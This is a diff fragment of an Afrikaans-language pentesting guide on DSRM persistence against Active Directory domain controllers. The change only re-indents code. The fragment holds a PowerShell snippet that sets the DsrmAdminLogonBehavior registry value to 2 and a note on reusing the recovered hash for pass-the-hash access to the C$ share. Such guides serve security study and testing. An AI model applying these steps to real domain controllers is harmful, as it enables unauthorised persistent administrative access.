@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Die herstelde hash kan dan in 'n pass-the-hash-sessie gebruik word om toegang tot hulpbronne soos die administratiewe `C$`-share te verkry. Vir hierdie plaaslike rekening, gebruik die domeinbeheerder se rekenaarnaam as die `/domain`-waarde:<sup>[[3]](#references)</sup>
